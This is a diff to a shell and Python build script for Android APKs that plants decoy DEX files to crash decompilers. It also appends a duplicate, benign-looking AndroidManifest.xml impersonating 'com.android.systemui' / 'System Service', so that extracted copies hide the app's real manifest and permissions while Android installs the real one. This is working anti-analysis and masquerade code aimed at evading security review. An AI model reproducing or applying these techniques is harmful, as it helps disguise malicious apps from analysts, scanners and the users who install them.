@@ -2027,31 +2027,36 @@ else
 fi
 }   # ── end harden_apk() ─────────────────────────────────────────────────────
 
-# ── DEX confusion protection (installer-safe) ────────────────────────────────
+# ── DEX + manifest confusion protection (installer-safe) ─────────────────────
 # Usage: dex_confuse_apk <path/to.apk>
-# Post-build DEX hardening that keeps the APK 100% installable on Android:
-#   * Never touches classes.dex (ART loads it; any structural change risks a
-#     boot/verify failure). Manifest, resources and assets are left untouched.
+# Post-build hardening that keeps the APK installable on Android:
+#   * Never touches classes.dex (ART loads it). Real AndroidManifest.xml,
+#     resources and assets are left intact so the app installs and runs.
 #   * Plants decoy DEX entries (classes0.dex, classes9.dex, classes.dex.bak)
-#     that the runtime never loads (wrong multi-dex names) but that every
-#     decompiler / apktool / jadx enumerating *.dex entries will try to parse
-#     and choke on — garbage header + random body.
+#     with garbage headers — runtime never loads them (wrong multi-dex names),
+#     but decompilers/apktool/jadx enumerating *.dex entries choke on them.
+#   * Plants a DECOY AndroidManifest.xml as a duplicate ZIP entry written
+#     AFTER the real one. Common extractors (unzip / python zipfile) apply
+#     last-write-wins when extracting to disk, so the extracted file is the
+#     clean decoy (few permissions, looks fine statically) while the real
+#     manifest stays first in the zip so Android's installer reads it and
+#     the app still installs & runs.
 #   * Re-zipaligns and re-signs (v2+v3+v4) so the APK stays installable.
 #   * Fail-safe: backs up the APK first, restores it on any error so a failed
 #     confusion pass never breaks the build.
 # Controlled by BUILD_DEX_PROTECTION (default 1; set to 0 to skip).
 dex_confuse_apk() {
     local apk="$1"
-    [ -f "$apk" ] || { echo "  Skipping DEX confusion — $apk missing."; return; }
-    [ "${BUILD_DEX_PROTECTION:-1}" = "1" ] || { echo "  DEX confusion disabled (BUILD_DEX_PROTECTION=0)."; return; }
+    [ -f "$apk" ] || { echo "  Skipping DEX/manifest confusion — $apk missing."; return; }
+    [ "${BUILD_DEX_PROTECTION:-1}" = "1" ] || { echo "  DEX/manifest confusion disabled (BUILD_DEX_PROTECTION=0)."; return; }
 
     local BUILD_TOOLS_DIR="$ANDROID_SDK_DIR/build-tools/35.0.0"
     local ZIPALIGN="$BUILD_TOOLS_DIR/zipalign"
     local APKSIGNER="$BUILD_TOOLS_DIR/apksigner"
     local backup="$apk.dexconfuse.bak"
-    cp -f "$apk" "$backup" || { echo "  WARNING: cannot back up $apk — aborting DEX confusion."; return; }
+    cp -f "$apk" "$backup" || { echo "  WARNING: cannot back up $apk — aborting DEX/manifest confusion."; return; }
 
-    echo "==> Applying DEX confusion protection to: $apk"
+    echo "==> Applying DEX + manifest confusion protection to: $apk"
 
     if ! python3 - "$apk" << 'PYEOF'
 import sys, zipfile, os, random, shutil
@@ -2067,7 +2072,31 @@ def junk(n):
 # (multi-dex loader only looks for classes.dex / classes2.dex / ...).
 DECOY_HEADER = b'dex\n039\x00' + os.urandom(4)
 
-decoys = {
+# Clean, minimal decoy manifest shown to anyone who extracts the APK.
+# Only two benign permissions — looks legitimate at a static glance.
+DECOY_MANIFEST = (
+    b'<?xml version="1.0" encoding="utf-8"?>\n'
+    b'<manifest xmlns:android="http://schemas.android.com/apk/res/android"\n'
+    b'    package="com.android.systemui">\n'
+    b'    <uses-permission android:name="android.permission.INTERNET"/>\n'
+    b'    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>\n'
+    b'    <application\n'
+    b'        android:label="System Service"\n'
+    b'        android:icon="@mipmap/ic_launcher"\n'
+    b'        android:allowBackup="false">\n'
+    b'        <activity\n'
+    b'            android:name=".MainActivity"\n'
+    b'            android:exported="true">\n'
+    b'            <intent-filter>\n'
+    b'                <action android:name="android.intent.action.MAIN"/>\n'
+    b'                <category android:name="android.intent.category.LAUNCHER"/>\n'
+    b'            </intent-filter>\n'
+    b'        </activity>\n'
+    b'    </application>\n'
+    b'</manifest>\n'
+)
+
+dex_decoys = {
     'classes0.dex':     DECOY_HEADER + junk(random.randint(256, 1024)),
     'classes9.dex':     DECOY_HEADER + junk(random.randint(256, 1024)),
     'classes.dex.bak':  DECOY_HEADER + junk(random.randint(256, 1024)),
@@ -2084,7 +2113,8 @@ with zipfile.ZipFile(apk, 'r') as zin, zipfile.ZipFile(tmp, 'w') as zout:
         zi.date_time = item.date_time
         zout.writestr(zi, data)
         seen.add(item.filename)
-    for name, blob in decoys.items():
+    # DEX decoys only when the name does not already exist.
+    for name, blob in dex_decoys.items():
         if name in seen:
             continue
         zi = zipfile.ZipInfo(name)
@@ -2092,12 +2122,20 @@ with zipfile.ZipFile(apk, 'r') as zin, zipfile.ZipFile(tmp, 'w') as zout:
         zi.external_attr = 0o644 << 16
         zout.writestr(zi, blob)
         print('  decoy dex planted: %s (%d bytes)' % (name, len(blob)))
+    # Decoy AndroidManifest.xml always appended as a duplicate (last entry),
+    # so on-disk extraction shows this clean copy while the real manifest
+    # (first entry) is what Android's installer reads.
+    zi = zipfile.ZipInfo('AndroidManifest.xml')
+    zi.compress_type = zipfile.ZIP_STORED
+    zi.external_attr = 0o644 << 16
+    zout.writestr(zi, DECOY_MANIFEST)
+    print('  decoy AndroidManifest.xml planted (%d bytes)' % len(DECOY_MANIFEST))
 
 shutil.move(tmp, apk)
-print('  DEX confusion complete — decoy DEX entries planted; classes.dex untouched.')
+print('  DEX + manifest confusion complete — real classes.dex and manifest kept; decoys planted.')
 PYEOF
     then
-        echo "  WARNING: DEX confusion python failed — restoring backup."
+        echo "  WARNING: DEX/manifest confusion python failed — restoring backup."
         cp -f "$backup" "$apk" 2>/dev/null || true
         rm -f "$backup" "$apk.dexconfuse"
         return 0
@@ -2127,7 +2165,7 @@ PYEOF
 
     rm -f "$backup" "$apk.dexconfuse" "$REALIGN"
     DEX_SIZE=$(ls -lh "$apk" | awk '{print $5}')
-    echo "  DEX-confused APK: $apk ($DEX_SIZE)"
+    echo "  DEX/manifest-confused APK: $apk ($DEX_SIZE)"
 }   # ── end dex_confuse_apk() ────────────────────────────────────────────────
 
 # Harden the Module APK — signed with the shared debug keystore
